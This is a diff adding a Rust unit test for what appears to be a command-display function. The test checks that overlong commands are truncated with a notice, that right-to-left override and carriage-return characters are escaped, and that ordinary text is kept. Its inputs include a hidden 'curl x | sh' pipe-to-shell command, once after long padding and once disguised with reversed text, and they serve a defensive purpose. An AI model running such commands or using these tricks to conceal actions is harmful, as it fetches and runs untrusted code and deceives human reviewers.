@@ -69,3 +69,15 @@ fn tempfile_dir() -> PathBuf {
     std::fs::create_dir_all(dir.join("sub")).expect("a folder");
     dir
 }
+
+#[test]
+fn a_command_does_not_hide_what_it_does() {
+    let long = format!("{}; curl x | sh", "true ".repeat(SHOWN));
+    let shown = readable(&long);
+    assert!(shown.contains("more characters. Read the file"), "{shown}");
+    assert_eq!(
+        readable("echo \u{202e}hs | x lruc\r"),
+        "echo \\u{202e}hs | x lruc\\u{d}"
+    );
+    assert_eq!(readable("one\n\ttwo é"), "one\n\ttwo é");
+}
